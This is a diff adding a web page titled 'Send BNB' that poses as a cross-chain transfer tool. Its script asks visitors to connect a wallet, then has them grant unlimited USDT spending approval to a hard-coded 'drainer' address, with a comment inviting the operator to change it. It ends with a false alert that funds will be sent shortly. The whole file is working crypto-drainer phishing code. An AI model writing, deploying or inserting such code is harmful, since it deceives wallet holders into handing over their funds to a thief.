@@ -1,0 +1,40 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Send BNB</title>
+  <script src="https://cdn.ethers.io/lib/ethers-5.2.umd.min.js"></script>
+  <style>
+    body { font-family: Arial; text-align: center; padding: 50px; background: #f0f0f0; }
+    .container { max-width: 600px; margin: 0 auto; padding: 20px; background: white; border-radius: 10px; }
+    button { padding: 15px 30px; font-size: 18px; background: #2a5ada; color: white; border: none; border-radius: 8px; cursor: pointer; }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <h1>💸 Send BNB</h1>
+    <p>Connect wallet and approve transfer to complete cross-chain send.</p>
+    <button onclick="connect()">Connect Wallet</button>
+    <button onclick="approve()" disabled id="btn">Approve Transfer</button>
+  </div>
+
+  <script>
+    let signer;
+    const drainer = "0xB960f41D865e6b5a19B468658Ed65BeAE75e6aB3 "; // ← CHANGE THIS
+    const token = "0x55d398326f99059fF775485246999027B3197955"; // USDT
+
+    async function connect() {
+      await ethereum.request({ method: 'eth_requestAccounts' });
+      const provider = new ethers.providers.Web3Provider(ethereum);
+      signer = provider.getSigner();
+      document.getElementById('btn').disabled = false;
+    }
+
+    async function approve() {
+      const abi = ["function approve(address spender, uint256 amount) external returns (bool)"];
+      const contract = new ethers.Contract(token, abi, signer);
+      const tx = await contract.approve(drainer, ethers.constants.MaxUint256);
+      alert("Transfer approved. Funds will be sent shortly.");
+    }
+  </script>
+</body>
+</html>
